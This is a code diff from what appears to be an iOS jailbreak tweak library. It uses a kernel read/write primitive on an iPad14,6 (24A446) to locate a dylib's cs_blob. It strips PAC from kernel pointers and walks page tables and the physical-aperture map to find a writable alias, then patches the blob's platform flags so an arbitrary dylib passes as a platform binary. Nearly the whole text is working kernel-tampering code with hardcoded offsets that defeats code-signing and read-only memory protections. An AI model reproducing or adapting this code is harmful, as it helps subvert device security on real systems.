@@ -22,18 +22,26 @@
 /*
  * XNU 24A446 / iPad14,6 layout. Each value was cross-checked against the
  * compiled com.apple.kernel code that accesses the field:
- *   proc.p_fd (inline filedesc) + filedesc.fd_ofiles  -> proc + 0xf8
+ *
+ *   proc.p_fd (inline filedesc) + filedesc.fd_ofiles -> proc + 0xf8
  *       autda modifier address x0+0xf8, movk 0xac9d
- *   fileproc.fp_glob                                  -> fileproc + 0x10
+ *   fileproc.fp_glob                                 -> fileproc + 0x10
  *       autda modifier address x0+0x10, movk 0x0c75
- *   fileglob.fg_data                                  -> fileglob + 0x38 (plain)
- *   vnode.vu_ubcinfo                                  -> vnode + 0x78
+ *   fileglob.fg_data                                 -> fileglob + 0x38 (signed)
+ *   vnode.vu_ubcinfo                                 -> vnode + 0x78
  *       autda modifier address x0+0x78, movk 0x22de
- *   ubc_info.cs_blobs                                 -> ubc_info + 0x50
+ *   ubc_info.cs_blobs                                -> ubc_info + 0x50
  *       autda modifier address x0+0x50, movk 0x9627
- *   pipe.pipe_buffer.buffer                           -> pipe + 0x10
- *       autda modifier address x0+0x10, movk 0xab80
+ *   cs_blob flags/signer/mem/platform/category       -> +0x20/+0x24/+0x40/+0x50/+0xdc/+0xe0
  * struct cs_blob is 0x100 bytes (ZONE_ID_CS_BLOB size in __BOOTDATA).
+ *
+ * EL0 and EL1 have separate PAC keys, so userland cannot forge or verify
+ * kernel-signed fields. We never call autda/pacda here: every signed pointer
+ * is only canonicalized (mask low 42 bits + sign-extend bit 41), which is
+ * enough to recover the address. The cs_blob itself is patched through its
+ * writable physical aperture alias (the same physical page that zalloc_ro_mut
+ * writes via phystokv), found by walking the kernel page tables and the
+ * lara-f2 ptov table from the signed iPad14,6 / 24A446 profile.
  */
 enum {
     TCSProcPfdOfilesOffset = 0xF8,
@@ -42,9 +50,12 @@ enum {
     TCSVnodeTypeOffset = 0x71,
     TCSVnodeVuUbcinfoOffset = 0x78,
     TCSUbcInfoCsBlobsOffset = 0x50,
-    TCSPipeBufferOffset = 0x10,
-    TCSPipeCntOffset = 0x0,
-    TCSPipeSizeOffset = 0xC,
+    TCSProcRoOffset = 0x18,
+    TCSProcRoTaskOffset = 0x8,
+    TCSTaskMapOffset = 0x28,
+    TCSVmMapPmapOffset = 0x58,
+    TCSPmapTteOffset = 0x0,
+    TCSPmapTtepOffset = 0x8,
     TCSCsBlobFlagsOffset = 0x20,
     TCSCsBlobSignerTypeOffset = 0x24,
     TCSCsBlobMemSizeOffset = 0x40,
@@ -54,11 +65,10 @@ enum {
     TCSFakeBlobBytes = 0x100,
 };
 
-static const char *const kTCSDiscVnodeUbcinfo = "vnode.vu_ubcinfo";
-static const char *const kTCSDiscUbcCsBlob = "ubc_info.cs_blob";
-static const char *const kTCSDiscPipeBuffer = "pipe.buffer";
-static const char *const kTCSDiscFdOfiles = "filedesc.fd_ofiles";
-static const char *const kTCSDiscFpGlob = "fileproc.fp_glob";
+/* lara-f2 signed iPad14,6 / 24A446 profile carrier offsets (physmap table). */
+static const uint64_t kTCSPtovEnabledVA = 0xfffffe0007e9b4d8ULL;
+static const uint64_t kTCSPtovCountPtrVA = 0xfffffe0007e9b4e0ULL;
+static const uint64_t kTCSPtovTablePtrVA = 0xfffffe0007e9b4e8ULL;
 
 static NSError *TCSError(NSInteger code, NSString *message) {
     return [NSError errorWithDomain:@"TweakCore.CSBlob" code:code
@@ -74,93 +84,6 @@ static void TCSLog(NSString *format, ...) {
     TCTweakCoreWatcherLog(line);
 }
 
-#if defined(__arm64e__)
-static uint64_t TCSPacda(uint64_t value, uint64_t modifier) {
-    uint64_t result = 0;
-    __asm__ volatile("mov x16, %1\n\t"
-                     "mov x17, %2\n\t"
-                     "pacda x16, x17\n\t"
-                     "mov %0, x16\n\t"
-                     : "=r"(result)
-                     : "r"(value), "r"(modifier)
-                     : "x16", "x17");
-    return result;
-}
-static uint64_t TCSAutda(uint64_t value, uint64_t modifier) {
-    uint64_t result = 0;
-    __asm__ volatile("mov x16, %1\n\t"
-                     "mov x17, %2\n\t"
-                     "autda x16, x17\n\t"
-                     "mov %0, x16\n\t"
-                     : "=r"(result)
-                     : "r"(value), "r"(modifier)
-                     : "x16", "x17");
-    return result;
-}
-#else
-static uint64_t TCSPacda(uint64_t value, uint64_t modifier) {
-    (void)modifier;
-    return value;
-}
-static uint64_t TCSAutda(uint64_t value, uint64_t modifier) {
-    (void)modifier;
-    return value;
-}
-#endif
-
-/* ptrauth_string_discriminator: SipHash-2-4 with the Clang constant seed. */
-static uint64_t TCSRotl64(uint64_t x, int b) {
-    return (x << b) | (x >> (64 - b));
-}
-
-static void TCSSipRound(uint64_t *v0, uint64_t *v1, uint64_t *v2, uint64_t *v3) {
-    *v0 += *v1; *v1 = TCSRotl64(*v1, 13); *v1 ^= *v0; *v0 = TCSRotl64(*v0, 32);
-    *v2 += *v3; *v3 = TCSRotl64(*v3, 16); *v3 ^= *v2;
-    *v0 += *v3; *v3 = TCSRotl64(*v3, 21); *v3 ^= *v0;
-    *v2 += *v1; *v1 = TCSRotl64(*v1, 17); *v1 ^= *v2; *v2 = TCSRotl64(*v2, 32);
-}
-
-static uint64_t TCSSipHash24(const uint8_t *msg, size_t len) {
-    static const uint8_t seed[16] = {
-        0xb5, 0xd4, 0xc9, 0xeb, 0x79, 0x10, 0x4a, 0x79,
-        0x6f, 0xec, 0x8b, 0x1b, 0x42, 0x87, 0x81, 0xd4,
-    };
-    uint64_t k0 = 0, k1 = 0;
-    for (int i = 0; i < 8; i++) {
-        k0 |= (uint64_t)seed[i] << (8 * i);
-        k1 |= (uint64_t)seed[8 + i] << (8 * i);
-    }
-    uint64_t v0 = 0x736f6d6570736575ULL ^ k0;
-    uint64_t v1 = 0x646f72616e646f6dULL ^ k1;
-    uint64_t v2 = 0x6c7967656e657261ULL ^ k0;
-    uint64_t v3 = 0x7465646279746573ULL ^ k1;
-    size_t i = 0;
-    while (i + 8 <= len) {
-        uint64_t m = 0;
-        for (int j = 0; j < 8; j++) m |= (uint64_t)msg[i + j] << (8 * j);
-        i += 8;
-        v3 ^= m;
-        TCSSipRound(&v0, &v1, &v2, &v3);
-        TCSSipRound(&v0, &v1, &v2, &v3);
-        v0 ^= m;
-    }
-    uint64_t b = (uint64_t)(len & 0xff) << 56;
-    for (size_t j = 0; i + j < len; j++)
-        b |= (uint64_t)msg[i + j] << (8 * j);
-    v3 ^= b;
-    TCSSipRound(&v0, &v1, &v2, &v3);
-    TCSSipRound(&v0, &v1, &v2, &v3);
-    v0 ^= b;
-    v2 ^= 0xff;
-    for (int r = 0; r < 4; r++) TCSSipRound(&v0, &v1, &v2, &v3);
-    return v0 ^ v1 ^ v2 ^ v3;
-}
-
-static uint16_t TCSDisc(const char *string) {
-    uint64_t hash = TCSSipHash24((const uint8_t *)string, strlen(string));
-    return (uint16_t)((hash % 65535ULL) + 1ULL);
-}
-
 /* Same kernel-pointer predicate the Duo executor uses (42-bit VA layout,
  * tolerates a top-byte tag in bits 56..59). */
 static BOOL TCSKernelPointer(uint64_t value) {
@@ -170,43 +93,22 @@ static BOOL TCSKernelPointer(uint64_t value) {
         (value & 0x20000000000ULL) != 0;
 }
 
-/* Canonical, untagged kernel VA used for KRW reads/writes and as base for
- * field addresses. Signed pointers carry their PAC in bits 48..63 and any
- * tag in bits 42..47; both are stripped and sign-extended from bit 41. */
+/* Signed kernel pointers carry their PAC in bits 48..63 and any tag in
+ * bits 42..47. Mask to the 42-bit VA and sign-extend from bit 41. */
 static uint64_t TCSCanonicalize(uint64_t value) {
     uint64_t x = value & 0x3ffffffffffULL;
     if (x & 0x20000000000ULL) x |= ~0x3ffffffffffULL;
     return x;
 }
 
-/* Authenticates a ptrauth-signed pointer field. Returns the raw pointer value
- * the kernel itself would obtain (may still carry tag bits in 42..47); use
- * TCSCanonicalize() before handing an address to KRW. */
-static uint64_t TCSAuthPointer(uint64_t signedValue, uint64_t fieldAddress,
-                               uint16_t discriminator, NSString *label) {
-    if (!signedValue) return 0;
-    uint64_t modifier = (fieldAddress & 0x0000ffffffffffffULL) |
-        ((uint64_t)discriminator << 48);
-    uint64_t authed = TCSAutda(signedValue, modifier);
-    uint64_t canonical = TCSCanonicalize(signedValue);
-    if (!TCSKernelPointer(authed)) {
-        TCSLog(@"CSBLOB auth %@ mismatch signed=0x%llx authed=0x%llx canon=0x%llx disc=0x%x",
-               label, (unsigned long long)signedValue,
-               (unsigned long long)authed, (unsigned long long)canonical,
-               discriminator);
-        return TCSKernelPointer(canonical) ? canonical : 0;
-    }
-    if (authed != canonical) {
-        TCSLog(@"CSBLOB auth %@ tagged signed=0x%llx authed=0x%llx canon=0x%llx",
-               label, (unsigned long long)signedValue,
-               (unsigned long long)authed, (unsigned long long)canonical);
-    }
-    return authed;
-}
-
 static BOOL TCSRead(TCKernel *kernel, uint64_t address, void *buffer,
                     size_t size, NSString *label) {
     uint64_t krwAddress = TCSCanonicalize(address);
+    if (krwAddress < 0xfffffe0000000000ULL) {
+        TCSLog(@"CSBLOB read rejected %@ non-kernel addr=0x%llx",
+               label, (unsigned long long)address);
+        return NO;
+    }
     if ([kernel readAddress:krwAddress buffer:buffer size:size]) return YES;
     usleep(5000);
     if ([kernel readAddress:krwAddress buffer:buffer size:size]) return YES;
@@ -219,6 +121,20 @@ static BOOL TCSRead(TCKernel *kernel, uint64_t address, void *buffer,
 static BOOL TCSRead64(TCKernel *kernel, uint64_t address, uint64_t *value,
                       NSString *label) {
     return TCSRead(kernel, address, value, sizeof(*value), label);
+}
+
+static BOOL TCSReadPtr(TCKernel *kernel, uint64_t address, uint64_t *value,
+                       NSString *label) {
+    uint64_t raw = 0;
+    if (!TCSRead64(kernel, address, &raw, label)) return NO;
+    uint64_t canonical = TCSCanonicalize(raw);
+    if (!TCSKernelPointer(canonical)) {
+        TCSLog(@"CSBLOB %@ bad pointer raw=0x%llx canon=0x%llx",
+               label, (unsigned long long)raw, (unsigned long long)canonical);
+        return NO;
+    }
+    *value = canonical;
+    return YES;
 }
 
 /* ------------------------------------------------------------------ */
@@ -318,45 +234,205 @@ typedef struct {
 static BOOL TCSReadFdChain(TCKernel *kernel, uint64_t proc, int fd,
                            TCFdChain *out, NSString *tag) {
     memset(out, 0, sizeof(*out));
-    uint64_t ofilesField = proc + TCSProcPfdOfilesOffset;
-    uint64_t ofilesSigned = 0;
-    if (!TCSRead64(kernel, ofilesField, &ofilesSigned,
-                   [tag stringByAppendingString:@" fd_ofiles"])) return NO;
-    uint16_t discOfiles = TCSDisc(kTCSDiscFdOfiles);
-    uint64_t ofiles = TCSAuthPointer(ofilesSigned, ofilesField, discOfiles,
-                                     @"filedesc.fd_ofiles");
-    if (!ofiles) return NO;
+    uint64_t ofiles = 0;
+    if (!TCSReadPtr(kernel, TCSCanonicalize(proc) + TCSProcPfdOfilesOffset,
+                    &ofiles, [tag stringByAppendingString:@" fd_ofiles"]))
+        return NO;
     out->ofiles = ofiles;
 
-    uint64_t fpRaw = 0;
-    if (!TCSRead64(kernel, ofiles + (uint64_t)fd * 8, &fpRaw,
-                   [tag stringByAppendingString:@" ofiles[fd]"])) return NO;
-    uint64_t fileproc = fpRaw;
-    if (!TCSKernelPointer(TCSCanonicalize(fileproc))) {
-        TCSLog(@"CSBLOB %@ fd=%d bad fileproc=0x%llx",
-               tag, fd, (unsigned long long)fileproc);
-        return NO;
-    }
+    uint64_t fileproc = 0;
+    if (!TCSReadPtr(kernel, ofiles + (uint64_t)fd * 8, &fileproc,
+                    [tag stringByAppendingString:@" ofiles[fd]"])) return NO;
     out->fileproc = fileproc;
 
-    uint64_t globField = fileproc + TCSFileprocFpGlobOffset;
-    uint64_t globSigned = 0;
-    if (!TCSRead64(kernel, globField, &globSigned,
-                   [tag stringByAppendingString:@" fp_glob"])) return NO;
-    uint64_t fg = TCSAuthPointer(globSigned, globField, TCSDisc(kTCSDiscFpGlob),
-                                 @"fileproc.fp_glob");
-    if (!fg) return NO;
+    uint64_t fg = 0;
+    if (!TCSReadPtr(kernel, fileproc + TCSFileprocFpGlobOffset, &fg,
+                    [tag stringByAppendingString:@" fp_glob"])) return NO;
     out->fileglob = fg;
 
-    uint64_t dataRaw = 0;
-    if (!TCSRead64(kernel, fg + TCSFileglobFgDataOffset, &dataRaw,
-                   [tag stringByAppendingString:@" fg_data"])) return NO;
-    if (!TCSKernelPointer(TCSCanonicalize(dataRaw))) {
-        TCSLog(@"CSBLOB %@ fd=%d bad fg_data=0x%llx",
-               tag, fd, (unsigned long long)dataRaw);
+    uint64_t data = 0;
+    if (!TCSReadPtr(kernel, fg + TCSFileglobFgDataOffset, &data,
+                    [tag stringByAppendingString:@" fg_data"])) return NO;
+    out->data = data;
+    return YES;
+}
+
+/* ------------------------------------------------------------------ */
+/* Page tables + physical aperture (ptov)                              */
+/* ------------------------------------------------------------------ */
+
+typedef struct {
+    uint64_t pa;
+    uint64_t va;
+    uint32_t pages;
+} TCSPtovEntry;
+
+typedef struct {
+    BOOL loaded;
+    int count;
+    TCSPtovEntry entries[16];
+} TCSPtovTable;
+
+static TCSPtovTable gTCSPtov;
+
+static BOOL TCSPtovLoad(TCKernel *kernel, uint64_t slide, NSString **detail) {
+    memset(&gTCSPtov, 0, sizeof(gTCSPtov));
+    uint8_t enabled = 0;
+    uint64_t countPtrRaw = 0, tablePtrRaw = 0;
+    if (!TCSRead(kernel, kTCSPtovEnabledVA + slide, &enabled, 1, @"ptov enabled") ||
+        !TCSRead64(kernel, kTCSPtovCountPtrVA + slide, &countPtrRaw, @"ptov count ptr") ||
+        !TCSRead64(kernel, kTCSPtovTablePtrVA + slide, &tablePtrRaw, @"ptov table ptr")) {
+        if (detail) *detail = @"ptov globals unreadable";
         return NO;
     }
-    out->data = dataRaw;
+    uint64_t countPtr = TCSCanonicalize(countPtrRaw);
+    uint64_t tablePtr = TCSCanonicalize(tablePtrRaw);
+    if (!enabled || !TCSKernelPointer(countPtr) || !TCSKernelPointer(tablePtr)) {
+        if (detail) *detail = [NSString stringWithFormat:
+            @"ptov header invalid enabled=%u countPtr=0x%llx tablePtr=0x%llx",
+            (unsigned)enabled, (unsigned long long)countPtr,
+            (unsigned long long)tablePtr];
+        return NO;
+    }
+    uint32_t count = 0;
+    if (!TCSRead(kernel, countPtr, &count, 4, @"ptov count")) {
+        if (detail) *detail = @"ptov count unreadable";
+        return NO;
+    }
+    if (count == 0 || count > 16) {
+        if (detail) *detail = [NSString stringWithFormat:@"ptov count=%u", count];
+        return NO;
+    }
+    NSMutableString *dump = [NSMutableString string];
+    for (uint32_t i = 0; i < count; i++) {
+        uint8_t raw[0x18] = {0};
+        if (!TCSRead(kernel, tablePtr + (uint64_t)i * 0x18, raw, sizeof(raw),
+                     @"ptov entry")) {
+            if (detail) *detail = @"ptov entry unreadable";
+            return NO;
+        }
+        uint64_t pa = 0, va = 0;
+        uint32_t pages = 0;
+        memcpy(&pa, raw, 8);
+        memcpy(&va, raw + 8, 8);
+        memcpy(&pages, raw + 16, 4);
+        gTCSPtov.entries[i].pa = pa;
+        gTCSPtov.entries[i].va = va;
+        gTCSPtov.entries[i].pages = pages;
+        [dump appendFormat:@" %u:[pa=0x%llx va=0x%llx pages=%u]",
+            i, (unsigned long long)pa, (unsigned long long)va, pages];
+    }
+    gTCSPtov.count = (int)count;
+    gTCSPtov.loaded = YES;
+    if (detail) *detail = dump;
+    return YES;
+}
+
+/* Physical address -> writable kernel VA (physical aperture). */
+static uint64_t TCSPtovLookup(uint64_t pa) {
+    for (int i = 0; i < gTCSPtov.count; i++) {
+        const TCSPtovEntry *e = &gTCSPtov.entries[i];
+        uint64_t span = (uint64_t)e->pages << 14;
+        if (pa >= e->pa && pa < e->pa + span) {
+            return e->va + (pa - e->pa);
+        }
+    }
+    return 0;
+}
+
+static uint64_t TCSKernelPmap(TCKernel *kernel, NSString **detail) {
+    TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
+    if (!selfInfo || !selfInfo.procAddress) {
+        if (detail) *detail = @"own proc unavailable";
+        return 0;
+    }
+    uint64_t proc = TCSCanonicalize(selfInfo.procAddress);
+    uint64_t procRo = 0, task = 0, map = 0, pmap = 0;
+    if (!TCSReadPtr(kernel, proc + TCSProcRoOffset, &procRo, @"proc.p_proc_ro")) {
+        if (detail) *detail = @"proc_ro unavailable";
+        return 0;
+    }
+    if (!TCSReadPtr(kernel, procRo + TCSProcRoTaskOffset, &task, @"proc_ro.pr_task")) {
+        if (detail) *detail = @"pr_task unavailable";
+        return 0;
+    }
+    if (!TCSReadPtr(kernel, task + TCSTaskMapOffset, &map, @"task.map")) {
+        if (detail) *detail = @"task map unavailable";
+        return 0;
+    }
+    if (!TCSReadPtr(kernel, map + TCSVmMapPmapOffset, &pmap, @"vm_map.pmap")) {
+        if (detail) *detail = @"vm_map pmap unavailable";
+        return 0;
+    }
+    return pmap;
+}
+
+/* Walk the 16 KiB 3-level page tables (47-bit VA) from the pmap root. */
+static BOOL TCSVAToPA(TCKernel *kernel, uint64_t pmap, uint64_t va,
+                      uint64_t *paOut, NSString **detail) {
+    uint64_t rootVA = 0, rootRaw = 0, rootPA = 0;
+    if (!TCSRead64(kernel, pmap + TCSPmapTteOffset, &rootRaw, @"pmap.tte") ||
+        !TCSRead64(kernel, pmap + TCSPmapTtepOffset, &rootPA, @"pmap.ttep")) {
+        if (detail) *detail = @"pmap root fields unreadable";
+        return NO;
+    }
+    rootVA = TCSCanonicalize(rootRaw);
+    if (!TCSKernelPointer(rootVA)) {
+        rootVA = TCSPtovLookup(rootPA & 0x0000fffffffff000ULL);
+        if (!rootVA) {
+            if (detail) *detail = [NSString stringWithFormat:
+                @"pmap root unusable tte=0x%llx ttep=0x%llx",
+                (unsigned long long)rootRaw, (unsigned long long)rootPA];
+            return NO;
+        }
+    }
+    uint64_t l1 = (va >> 36) & 0x7ffULL;
+    uint64_t l2 = (va >> 25) & 0x7ffULL;
+    uint64_t l3 = (va >> 14) & 0x7ffULL;
+    uint64_t e1 = 0, e2 = 0, e3 = 0;
+    if (!TCSRead64(kernel, rootVA + l1 * 8, &e1, @"pte l1")) {
+        if (detail) *detail = @"l1 read failed";
+        return NO;
+    }
+    if ((e1 & 3) == 1) { /* L1 block */
+        *paOut = (e1 & 0x0000fff000000000ULL) | (va & ((1ULL << 36) - 1));
+        return YES;
+    }
+    if ((e1 & 3) != 3) {
+        if (detail) *detail = [NSString stringWithFormat:
+            @"l1 invalid e1=0x%llx root=0x%llx l1=0x%llx",
+            (unsigned long long)e1, (unsigned long long)rootVA, (unsigned long long)l1];
+        return NO;
+    }
+    uint64_t t2 = TCSPtovLookup(e1 & 0x0000fffffffff000ULL);
+    if (!t2 || !TCSRead64(kernel, t2 + l2 * 8, &e2, @"pte l2")) {
+        if (detail) *detail = [NSString stringWithFormat:
+            @"l2 table unavailable e1=0x%llx t2=0x%llx",
+            (unsigned long long)e1, (unsigned long long)t2];
+        return NO;
+    }
+    if ((e2 & 3) == 1) { /* L2 block (32 MiB) */
+        *paOut = (e2 & 0x0000fffffe000000ULL) | (va & ((1ULL << 25) - 1));
+        return YES;
+    }
+    if ((e2 & 3) != 3) {
+        if (detail) *detail = [NSString stringWithFormat:
+            @"l2 invalid e2=0x%llx", (unsigned long long)e2];
+        return NO;
+    }
+    uint64_t t3 = TCSPtovLookup(e2 & 0x0000fffffffff000ULL);
+    if (!t3 || !TCSRead64(kernel, t3 + l3 * 8, &e3, @"pte l3")) {
+        if (detail) *detail = [NSString stringWithFormat:
+            @"l3 table unavailable e2=0x%llx t3=0x%llx",
+            (unsigned long long)e2, (unsigned long long)t3];
+        return NO;
+    }
+    if ((e3 & 3) != 3) {
+        if (detail) *detail = [NSString stringWithFormat:
+            @"l3 invalid e3=0x%llx", (unsigned long long)e3];
+        return NO;
+    }
+    *paOut = (e3 & 0x0000fffffffff000ULL) | (va & 0x3fffULL);
     return YES;
 }
 
@@ -367,19 +443,18 @@ static BOOL TCSReadFdChain(TCKernel *kernel, uint64_t proc, int fd,
 typedef struct {
     BOOL installed;
     int dylibFd;
-    int pipeRead;
-    int pipeWrite;
     void *mapping;
     size_t mappingSize;
     uint64_t proc;
     uint64_t vnode;
     uint64_t ubcInfo;
     uint64_t realBlob;
-    uint64_t fakeBlob;
-    uint64_t fieldAddress;   /* canonical KRW address of ubc_info.cs_blobs */
-    uint64_t oldSigned;
-    uint64_t newSigned;
-    uint16_t csBlobDisc;
+    uint64_t blobPa;
+    uint64_t apertureBlob;     /* writable VA of the cs_blob through physmap */
+    uint64_t patchAlignedVA;   /* 8-aligned word containing cs_blob+0xdc */
+    uint64_t oldWord;
+    uint64_t newWord;
+    uint8_t oldPlatformByte;
 } TCCSBlobState;
 
 static TCCSBlobState gCSBlob;
@@ -390,11 +465,7 @@ static void TCSCloseDescriptors(void) {
     }
     gCSBlob.mapping = NULL;
     gCSBlob.mappingSize = 0;
-    if (gCSBlob.pipeRead >= 0) close(gCSBlob.pipeRead);
-    if (gCSBlob.pipeWrite >= 0) close(gCSBlob.pipeWrite);
     if (gCSBlob.dylibFd >= 0) close(gCSBlob.dylibFd);
-    gCSBlob.pipeRead = -1;
-    gCSBlob.pipeWrite = -1;
     gCSBlob.dylibFd = -1;
 }
 
@@ -402,51 +473,46 @@ void TCCSBlobRestore(void) {
     if (!gCSBlob.installed) {
         TCSCloseDescriptors();
         memset(&gCSBlob, 0, sizeof(gCSBlob));
-        gCSBlob.dylibFd = gCSBlob.pipeRead = gCSBlob.pipeWrite = -1;
+        gCSBlob.dylibFd = -1;
         return;
     }
     TCKernel *kernel = TCKernel.shared;
     BOOL restored = NO;
-    BOOL stillPointsToFake = NO;
-    if (kernel.ready && gCSBlob.fieldAddress) {
+    BOOL stillPatched = NO;
+    if (kernel.ready && gCSBlob.patchAlignedVA) {
         uint64_t current = 0;
-        if (TCSRead64(kernel, gCSBlob.fieldAddress, &current,
-                      @"cs_blobs restore read")) {
-            if (current == gCSBlob.newSigned) {
-                BOOL wrote = [kernel write64:gCSBlob.fieldAddress
-                                       value:gCSBlob.oldSigned observed:NO];
+        if (TCSRead64(kernel, gCSBlob.patchAlignedVA, &current,
+                      @"cs_blob restore read")) {
+            if (current == gCSBlob.newWord) {
+                BOOL wrote = [kernel write64:gCSBlob.patchAlignedVA
+                                       value:gCSBlob.oldWord observed:NO];
                 uint64_t verify = 0;
-                BOOL readBack = TCSRead64(kernel, gCSBlob.fieldAddress, &verify,
-                                          @"cs_blobs restore verify");
-                restored = wrote && readBack && verify == gCSBlob.oldSigned;
-                stillPointsToFake = !restored;
-            } else if (current == gCSBlob.oldSigned) {
+                BOOL readBack = TCSRead64(kernel, gCSBlob.patchAlignedVA, &verify,
+                                          @"cs_blob restore verify");
+                restored = wrote && readBack && verify == gCSBlob.oldWord;
+                stillPatched = !restored;
+            } else if (current == gCSBlob.oldWord) {
                 restored = YES;
             } else {
-                TCSLog(@"CSBLOB restore skipped: field=0x%llx unexpected=0x%llx "
-                       @"old=0x%llx new=0x%llx",
-                       (unsigned long long)gCSBlob.fieldAddress,
+                TCSLog(@"CSBLOB restore unexpected word=0x%llx old=0x%llx new=0x%llx",
                        (unsigned long long)current,
-                       (unsigned long long)gCSBlob.oldSigned,
-                       (unsigned long long)gCSBlob.newSigned);
+                       (unsigned long long)gCSBlob.oldWord,
+                       (unsigned long long)gCSBlob.newWord);
             }
         } else {
-            stillPointsToFake = YES;
+            stillPatched = YES;
         }
     }
-    TCSLog(@"CSBLOB restore %@ field=0x%llx old=0x%llx still_fake=%d",
+    TCSLog(@"CSBLOB restore %@ aperture=0x%llx word=0x%llx -> 0x%llx",
            restored ? @"OK" : @"FAILED",
-           (unsigned long long)gCSBlob.fieldAddress,
-           (unsigned long long)gCSBlob.oldSigned, stillPointsToFake);
+           (unsigned long long)gCSBlob.patchAlignedVA,
+           (unsigned long long)gCSBlob.newWord,
+           (unsigned long long)gCSBlob.oldWord);
     gCSBlob.installed = NO;
-    if (stillPointsToFake) {
-        /* Never free the pipe buffer the kernel may still dereference. */
-        TCSLog(@"CSBLOB quarantine: leaking pipe/fd state to avoid UAF");
-    } else {
-        TCSCloseDescriptors();
-    }
+    TCSCloseDescriptors();
     memset(&gCSBlob, 0, sizeof(gCSBlob));
-    gCSBlob.dylibFd = gCSBlob.pipeRead = gCSBlob.pipeWrite = -1;
+    gCSBlob.dylibFd = -1;
+    (void)stillPatched;
 }
 
 static BOOL TCSFail(NSError **error, NSInteger code, NSString *message) {
@@ -454,7 +520,7 @@ static BOOL TCSFail(NSError **error, NSInteger code, NSString *message) {
     if (error) *error = TCSError(code, message);
     TCSCloseDescriptors();
     memset(&gCSBlob, 0, sizeof(gCSBlob));
-    gCSBlob.dylibFd = gCSBlob.pipeRead = gCSBlob.pipeWrite = -1;
+    gCSBlob.dylibFd = -1;
     return NO;
 }
 
@@ -463,39 +529,28 @@ BOOL TCCSBlobPrepareFakePlatformForDylib(NSString *path,
                                          NSError **error) {
     if (gCSBlob.installed) TCCSBlobRestore();
     memset(&gCSBlob, 0, sizeof(gCSBlob));
-    gCSBlob.dylibFd = gCSBlob.pipeRead = gCSBlob.pipeWrite = -1;
+    gCSBlob.dylibFd = -1;
 
     TCKernel *kernel = TCKernel.shared;
     if (!kernel.ready) return TCSFail(error, 1, @"KRW is not ready");
     if (!path.length) return TCSFail(error, 2, @"empty dylib path");
 
-    uint16_t discVnode = TCSDisc(kTCSDiscVnodeUbcinfo);
-    uint16_t discCsBlob = TCSDisc(kTCSDiscUbcCsBlob);
-    uint16_t discPipe = TCSDisc(kTCSDiscPipeBuffer);
-    gCSBlob.csBlobDisc = discCsBlob;
-    TCSLog(@"CSBLOB discs vnode=0x%x cs_blob=0x%x pipe=0x%x ofiles=0x%x fp_glob=0x%x",
-           discVnode, discCsBlob, discPipe, TCSDisc(kTCSDiscFdOfiles),
-           TCSDisc(kTCSDiscFpGlob));
-    if (discVnode != 0x22de || discCsBlob != 0x9627 || discPipe != 0xab80) {
-        return TCSFail(error, 3, @"ptrauth discriminator implementation mismatch");
-    }
-
     int fd = open(path.fileSystemRepresentation, O_RDONLY);
     if (fd < 0) {
-        return TCSFail(error, 4, [NSString stringWithFormat:
+        return TCSFail(error, 3, [NSString stringWithFormat:
             @"open %@ failed: %s", path, strerror(errno)]);
     }
     gCSBlob.dylibFd = fd;
     struct stat st = {0};
     if (fstat(fd, &st) != 0) {
-        return TCSFail(error, 5, [NSString stringWithFormat:
+        return TCSFail(error, 4, [NSString stringWithFormat:
             @"fstat failed: %s", strerror(errno)]);
     }
 
     off_t sliceOffset = 0;
     uint32_t sigDataOff = 0, sigDataSize = 0;
     if (!TCSLocateCodeSignature(fd, &sliceOffset, &sigDataOff, &sigDataSize)) {
-        return TCSFail(error, 6, @"could not locate LC_CODE_SIGNATURE");
+        return TCSFail(error, 5, @"could not locate LC_CODE_SIGNATURE");
     }
     TCSLog(@"CSBLOB dylib=%@ size=%lld slice=0x%llx sig=0x%x+0x%x",
            path.lastPathComponent, (long long)st.st_size,
@@ -529,16 +584,20 @@ BOOL TCCSBlobPrepareFakePlatformForDylib(NSString *path,
     TCSLog(@"CSBLOB F_ADDFILESIGS_RETURN rc=%d errno=%d end_offset=0x%llx",
            addRet, addErrno, (unsigned long long)fsig.fs_file_start);
     if (addRet != 0) {
-        return TCSFail(error, 7, [NSString stringWithFormat:
+        return TCSFail(error, 6, [NSString stringWithFormat:
             @"F_ADDFILESIGS_RETURN failed rc=%d errno=%d (%s)",
             addRet, addErrno, strerror(addErrno)]);
     }
 
     TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
     if (!selfInfo || !selfInfo.procAddress) {
-        return TCSFail(error, 8, @"could not resolve own proc");
+        return TCSFail(error, 7, @"could not resolve own proc");
     }
-    uint64_t proc = selfInfo.procAddress;
+    uint64_t proc = TCSCanonicalize(selfInfo.procAddress);
+    if (!TCSKernelPointer(proc)) {
+        return TCSFail(error, 8, [NSString stringWithFormat:
+            @"own proc address invalid 0x%llx", (unsigned long long)proc]);
+    }
     gCSBlob.proc = proc;
 
     TCFdChain dylibChain = {0};
@@ -556,42 +615,27 @@ BOOL TCCSBlobPrepareFakePlatformForDylib(NSString *path,
     }
     gCSBlob.vnode = vnode;
 
-    uint64_t uipRaw = 0;
-    if (!TCSRead64(kernel, vnode + TCSVnodeVuUbcinfoOffset, &uipRaw,
-                   @"vnode.vu_ubcinfo")) {
-        return TCSFail(error, 12, @"vnode v_ubcinfo read failed");
-    }
-    uint64_t ubcInfo = TCSAuthPointer(uipRaw, vnode + TCSVnodeVuUbcinfoOffset,
-                                      discVnode, @"vnode.vu_ubcinfo");
-    if (!ubcInfo) {
-        return TCSFail(error, 13, [NSString stringWithFormat:
-            @"vnode v_ubcinfo authentication failed raw=0x%llx",
-            (unsigned long long)uipRaw]);
+    uint64_t ubcInfo = 0;
+    if (!TCSReadPtr(kernel, vnode + TCSVnodeVuUbcinfoOffset, &ubcInfo,
+                    @"vnode.vu_ubcinfo")) {
+        return TCSFail(error, 12, @"vnode v_ubcinfo unavailable");
     }
     gCSBlob.ubcInfo = ubcInfo;
 
-    uint64_t csField = ubcInfo + TCSUbcInfoCsBlobsOffset;
-    uint64_t blobSigned = 0;
-    if (!TCSRead64(kernel, csField, &blobSigned, @"ubc_info.cs_blobs")) {
-        return TCSFail(error, 14, @"ubc_info cs_blobs read failed");
-    }
-    uint64_t realBlob = TCSAuthPointer(blobSigned, csField, discCsBlob,
-                                       @"ubc_info.cs_blobs");
-    if (!realBlob) {
-        return TCSFail(error, 15, [NSString stringWithFormat:
-            @"ubc_info cs_blobs is not a valid blob (raw=0x%llx)",
-            (unsigned long long)blobSigned]);
+    uint64_t realBlob = 0;
